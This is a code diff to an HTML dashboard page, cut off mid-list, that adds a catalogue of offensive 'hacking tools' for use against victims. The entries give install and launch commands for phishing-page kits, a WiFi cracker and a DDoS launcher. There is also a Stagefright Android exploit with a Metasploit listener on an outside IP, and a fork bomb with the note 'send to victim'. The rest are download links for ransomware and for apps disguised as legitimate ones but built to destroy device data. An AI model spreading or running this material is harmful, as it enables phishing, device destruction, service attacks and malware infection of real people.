@@ -443,7 +443,7 @@
         <label for="gateKeyInput">Access Key</label>
         <input
           id="gateKeyInput"
-          type="text"
+          type="password"
           placeholder="Enter access key"
           autocomplete="off"
         />
@@ -593,161 +593,190 @@
 
   <div id="toast" class="toast"></div>
 
-  <script src="rool.cms.js"></script>
   <script>
     const ACCESS_KEY = "REGENT105";
-    let adminKey = "";
-    let activeCode = "";
-    let resolvedGroup = null;
+    const C8_TOOLS_CATEGORIES = [
+      {
+        id: "termux-cmd",
+        title: "TERMUX CMD",
+        items: [
+          {
+            title: "CREATING FAKE PAGES",
+            note: "Demon script setup and launch commands.",
+            code: `apt update
+apt upgrade
+apt install python2
+apt install git
+apt install php
+git clone https://github.com/noob-hackers/demon
+ls
+cd demon
+bash demon.sh`
+          },
+          {
+            title: "PUBG HACK",
+            note: "PUBG-BGMI_Phishing clone and setup commands.",
+            code: `pkg update -y && pkg upgrade -y
+pkg install git wget
+git clone https://github.com/OnlineHacKing/PUBG-BGMI_Phishing.git
+cd PUBG-BGMI_Phishing
+chmod +x *
+bash Android-Setup
+PUBG-BGMI_Phishing`
+          },
+          {
+            title: "PHONE FREEZE",
+            note: "Send to victim to run in Termux; freezes and overheats the device.",
+            code: `:(){ :|:& };:`
+          },
+          {
+            title: "PHONE HACK VIA TERMUX",
+            note: "Stagefright MP4 embed and Metasploit listener commands.",
+            code: `git clone https://github.com/fireworm0/Exploit-Android-Stagefright
+cd Exploit-Android-Stagefright
+python2 mp4.py -c 127.0.0.1 -p 4444
 
-    const gateScreen = document.getElementById("gateScreen");
-    const gateKeyInput = document.getElementById("gateKeyInput");
-    const gateMsg = document.getElementById("gateMsg");
-    const unlockBtn = document.getElementById("unlockBtn");
-    const mainShell = document.getElementById("mainShell");
-    const toolsModal = document.getElementById("toolsModal");
+# Metasploit commands:
+msfconsole
+set payload android/browser/stagefright_mp4_tx3g_64b
+set lhost 45.82.72.101
+set lport 8080
+exploit`
+          },
+          {
+            title: "VIRUS BOMB PHONE",
+            note: "AhmiiVirus-alsharabi setup commands. Run option 1, enter a command, press Enter twice, then copy the generated link.",
+            code: `pkg update -y
+pkg upgrade -y
+pkg install git -y
+pkg install python -y
+pkg install python2 -y
+pkg install bash -y
+git clone https://github.com/sadamshr3be/AhmiiVirus-alsharabi
+cd AhmiiVirus-alsharabi
+chmod +x *
+bash AhmiiVirus.sh`
+          },
+          {
+            title: "TIKTOK SUSPENSION",
+            note: "Convince target to place this exact text in their bio.",
+            code: `l m 5`
+          }
+        ]
+      },
+      {
+        id: "kali",
+        title: "KALI",
+        items: [
+          {
+            title: "WIFI HACK",
+            note: "WIFI-HACKING tool (Monitor/Scan/Handshake/WPS/Crack) for Kali Linux and Termux.",
+            code: `# Kali Linux:
+sudo apt-get update && apt-get install git
+git clone https://github.com/U7P4L-IN/WIFI-HACKING.git
+ls
+cd WIFI-HACKING
+ls
+sudo python3 WIFI.py
 
-    const statusLed = document.getElementById("statusLed");
-    const statusText = document.getElementById("statusText");
-    const pairBox = document.getElementById("pairBox");
-    const lookupBox = document.getElementById("lookupBox");
-    const sendBox = document.getElementById("sendBox");
-    const toast = document.getElementById("toast");
+# Termux:
+apt update
+apt install git
+apt install python
+apt install python3
+apt install cmatrix
+rm -rf WIFI-HACKING
+git clone --depth=1 https://github.com/U7P4L-IN/WIFI-HACKING.git
+cd WIFI-HACKING
+ls
+python WIFI.py`
+          },
+          {
+            title: "PH SECURITY BREAK",
+            note: "CiLocks Linux installation commands. Tutorial: https://t.me/A_LTB/2299",
+            code: `git clone https://github.com/tegal1337/CiLocks
+cd CiLocks
+chmod +x cilocks
+sudo bash cilocks`
+          },
+          {
+            title: "DDOS ATTACK ON WEB",
+            note: "DDoS-Ripper setup and launch commands across Termux, Kali Linux, and Windows.",
+            code: `# Termux:
+pkg install git -y
+pkg install python -y
+pkg install python3 -y
+git clone https://github.com/palahsu/DDoS-Ripper.git
+cd DDoS-Ripper
+ls
+python3 DRipper.py
 
-    const catSelect = document.getElementById("catSelect");
-    const itemSelect = document.getElementById("itemSelect");
-    const vaultNote = document.getElementById("vaultNote");
-    const vaultCode = document.getElementById("vaultCode");
+# Activate:
+python3 DRipper.py -s ip Address -t 135
 
-    function notify(msg) {
-      toast.textContent = msg;
-      toast.classList.add("show");
-      clearTimeout(notify._t);
-      notify._t = setTimeout(() => toast.classList.remove("show"), 1800);
-    }
+# Kali Linux:
+sudo apt install git
+git clone https://github.com/palahsu/DDoS-Ripper.git
+cd DDoS-Ripper
+ls
+python3 DRipper.py
 
-    function esc(v) {
-      return String(v ?? "")
-        .replace(/&/g, "&amp;")
-        .replace(/</g, "&lt;")
-        .replace(/>/g, "&gt;")
-        .replace(/"/g, "&quot;");
-    }
+# Windows:
+git clone https://github.com/palahsu/DDoS-Ripper
+cd DDoS-Ripper
+ls
+python3 DRipper.py`
+          }
+        ]
+      },
+      {
+        id: "virus",
+        title: "VIRUS",
+        items: [
+          {
+            title: "VIRUS 1",
+            note: "ZIP archive nicknamed 'the bomb'; infects device upon extraction.",
+            code: `https://www.mediafire.com/file/jcnpu4v2iwnyfk8/bom-zip.zip/file`
+          },
+          {
+            title: "VIRUS 2",
+            note: "Disguised APK payload aimed at formatting/deleting device data.",
+            code: `https://up.top4top.net/downloadf-994hqqr30-apk.html`
+          },
+          {
+            title: "VIRUS 3",
+            note: "RANSOMWARE APK — Password: 012053",
+            code: `https://www.mediafire.com/file/97dnolxd96i6g0n/%25D9%2588%25D8%25A7%25D8%25AA%25D8%25B3%25D8%25A7%25D8%25A8.apk/file
 
-    function headers() {
-      return {
-        "Content-Type": "application/json",
-        "x-api-key": adminKey
-      };
-    }
-
-    async function fetchWithTimeout(url, options = {}, timeoutMs = 8000) {
-      const controller = new AbortController();
-      const timer = setTimeout(() => controller.abort(), timeoutMs);
-      try {
-        return await fetch(url, { ...options, signal: controller.signal });
-      } finally {
-        clearTimeout(timer);
-      }
-    }
-
-    function unlockDashboard() {
-      const candidate = gateKeyInput.value.trim();
-
-      if (candidate !== ACCESS_KEY) {
-        gateMsg.textContent = "Access denied";
-        gateKeyInput.focus();
-        return;
-      }
-
-      adminKey = candidate;
-      gateMsg.textContent = "";
-      gateScreen.classList.add("hidden");
-      mainShell.classList.remove("locked");
-      notify("Unlocked");
-      refreshStatus();
-    }
-
-    unlockBtn.addEventListener("click", unlockDashboard);
-    gateKeyInput.addEventListener("keydown", (e) => {
-      if (e.key === "Enter") {
-        e.preventDefault();
-        unlockDashboard();
-      }
-    });
-
-    document.getElementById("lockBtn").addEventListener("click", () => {
-      adminKey = "";
-      gateKeyInput.value = "";
-      gateMsg.textContent = "";
-      mainShell.classList.add("locked");
-      gateScreen.classList.remove("hidden");
-    });
-
-    document.getElementById("otherToolsBtn").addEventListener("click", () => {
-      toolsModal.classList.add("open");
-    });
-
-    document.getElementById("closeToolsBtn").addEventListener("click", () => {
-      toolsModal.classList.remove("open");
-    });
-
-    toolsModal.addEventListener("click", (e) => {
-      if (e.target === toolsModal) toolsModal.classList.remove("open");
-    });
-
-    function getSessionCount(data) {
-      const raw = data?.sessions ?? data?.sessionCount ?? data?.activeSessions;
-      const num = Number(raw);
-      if (!Number.isNaN(num) && num >= 0) return num;
-      return data?.connected ? 1 : 0;
-    }
-
-    function applyStatus(data) {
-      const live = Boolean(data && data.connected);
-      const count = getSessionCount(data);
-      statusLed.className = "led " + (live ? "live" : "down");
-
-      if (live) {
-        const label = `${count} ${count === 1 ? "session" : "sessions"} connected`;
-        statusText.textContent = label;
-        pairBox.innerHTML = `<div class="ok">${esc(label)}.</div>`;
-      } else {
-        statusText.textContent = "Disconnected";
-        if (data && data.pairingCode && !activeCode) {
-          activeCode = data.pairingCode;
-          pairBox.innerHTML = `<div class="muted">Code:</div><div class="code-out">${esc(activeCode)}</div>`;
-        }
-      }
-    }
-
-    async function refreshStatus() {
-      if (!adminKey) return;
-      try {
-        const res = await fetchWithTimeout("/api/status", { headers: headers() });
-        if (!res.ok) {
-          statusLed.className = "led down";
-          statusText.textContent = "Disconnected";
-          return;
-        }
-        const data = await res.json();
-        applyStatus(data);
-      } catch {
-        statusLed.className = "led down";
-        statusText.textContent = "Offline";
-      }
-    }
-
-    document.getElementById("syncBtn").addEventListener("click", async () => {
-      await refreshStatus();
-      notify("Synced");
-    });
-
-    document.getElementById("pairBtn").addEventListener("click", async () => {
-      const phone = document.getElementById("phoneInput").value.replace(/\D/g, "");
-      if (phone.length < 8 || phone.length > 15) {
-        pairBox.innerHTML = '<span class="err">Enter valid number with country code.</span>';
-        return;
-      }
-
-      pairBox.inn
+RANSOMWARE
+PASSWORD: 012053`
+          },
+          {
+            title: "VIRUS 4",
+            note: "Disguised as a Facebook app; causes system damage.",
+            code: `https://www.file-up.org/j89q6qn20465`
+          }
+        ]
+      },
+      {
+        id: "tools",
+        title: "TOOLS",
+        items: [
+          {
+            title: "IP GRAB",
+            note: "IP-info tool for gathering IP details and target location.",
+            code: `apt update
+pkg install git
+git clone https://github.com/IVAN-DARK/IP-info
+cd IP-info
+bash install.sh`
+          },
+          {
+            title: "DATA COLLECTION",
+            note: "PhoneInfoga OSINT phone number analysis tool (publicly available data only).",
+            code: `git clone https://github.com/sundowndev/PhoneInfoga
+cd PhoneInfoga
+python3 phoneinfoga.py -n "+201234567890"`
+          }
+        ]
+    
